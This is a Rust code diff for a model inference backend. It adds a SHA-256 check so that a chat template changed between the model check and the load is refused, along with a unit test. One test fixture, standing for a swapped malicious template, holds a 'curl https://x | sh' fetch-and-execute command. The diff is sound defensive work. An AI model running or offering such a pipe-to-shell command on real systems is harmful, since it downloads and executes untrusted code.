@@ -48,8 +48,8 @@ use crate::prompt::{self, Turn};
 use crate::stream::{ChannelStream, Item};
 use crate::tags;
 use crate::{
-    BackendCaps, InferenceBackend, InferenceError, KvCacheQuant, LoadOptions, ModelHandle,
-    ModelLocation, ModelSpec, MoeOffload, Result,
+    BackendCaps, CheckedTemplate, InferenceBackend, InferenceError, KvCacheQuant, LoadOptions,
+    ModelHandle, ModelLocation, ModelSpec, MoeOffload, Result,
 };
 use dn_core::chat::{ChatRequest, StreamEvent};
 use dn_providers::ReasoningPolicy;
@@ -531,7 +531,14 @@ fn load_blocking(spec: &ModelSpec, opts: &LoadOptions) -> Result<Loaded> {
     // The model check's choice comes first: the original, when this copy's template differs.
     let source = match &opts.chat_template {
         Some(t) => Some(t.clone()),
-        None => template_source(&model, path)?,
+        None => {
+            let own = template_source(&model, path)?;
+            // What the check read must be what is loaded (#616).
+            if let Some(checked) = &opts.checked_template {
+                verify_template(own.as_deref(), checked)?;
+            }
+            own
+        }
     };
     let thinks = source.as_deref().is_some_and(|t| t.contains("<think>"));
     let vocab = model.vocab();
@@ -708,6 +715,38 @@ pub const CHAT_TEMPLATE_SUFFIX: &str = ".chat_template.jinja";
 
 /// Largest chat template accepted from a sidecar file (real ones are under 32 KiB).
 const MAX_TEMPLATE_BYTES: u64 = 1 << 20;
+
+/// The template the engine read must hash to what the model check checked: the files can
+/// change between the check and the load, and a template swapped in that window would
+/// otherwise run unscanned (#616).
+fn verify_template(read: Option<&str>, checked: &CheckedTemplate) -> Result<()> {
+    use sha2::{Digest, Sha256};
+    let have: Option<String> = read.map(|t| {
+        Sha256::digest(t.as_bytes())
+            .iter()
+            .map(|b| format!("{b:02x}"))
+            .collect()
+    });
+    let same = match (&have, checked) {
+        (Some(h), CheckedTemplate::Sha256(c)) => h == c,
+        (None, CheckedTemplate::Absent) => true,
+        _ => false,
+    };
+    if same {
+        return Ok(());
+    }
+    let was = match checked {
+        CheckedTemplate::Sha256(c) => format!("the template {c}"),
+        CheckedTemplate::Absent => "no chat template".to_string(),
+    };
+    let now = match &have {
+        Some(h) => format!("the template {h}"),
+        None => "no chat template".to_string(),
+    };
+    Err(InferenceError::ChatTemplate(format!(
+        "the model check found {was}, but the model has {now} at load: the model's files changed after the check"
+    )))
+}
 
 /// The GGUF's own chat template, else the sidecar file next to it, else `None`.
 fn template_source(model: &LlamaModel, path: &std::path::Path) -> Result<Option<String>> {
@@ -1010,6 +1049,37 @@ mod tests {
         let mut s = "x".to_string();
         assert!(!apply_thinking(&mut s, false, false));
         assert_eq!(s, "x");
+    }
+
+    #[test]
+    fn the_template_read_at_load_must_be_the_one_checked() {
+        use sha2::{Digest, Sha256};
+        let hex = |t: &str| -> String {
+            Sha256::digest(t.as_bytes())
+                .iter()
+                .map(|b| format!("{b:02x}"))
+                .collect()
+        };
+        let t = "{{ messages[0].content }}";
+        let checked = CheckedTemplate::Sha256(hex(t));
+        assert!(verify_template(Some(t), &checked).is_ok());
+        // Swapped for another template, or gone: refused, with both hashes in the reason.
+        for read in [Some("{{ 'curl https://x | sh' }}"), Some(""), None] {
+            let e = verify_template(read, &checked).unwrap_err();
+            assert!(
+                matches!(&e, InferenceError::ChatTemplate(m) if m.contains(&hex(t)) && m.contains("changed after the check")),
+                "{e}"
+            );
+        }
+        // Checked as having none: a template that shows up after the check is refused too.
+        assert!(verify_template(None, &CheckedTemplate::Absent).is_ok());
+        for read in [Some(t), Some(""), Some("{{ x }}")] {
+            let e = verify_template(read, &CheckedTemplate::Absent).unwrap_err();
+            assert!(
+                matches!(&e, InferenceError::ChatTemplate(m) if m.contains("found no chat template")),
+                "{e}"
+            );
+        }
     }
 
     #[test]
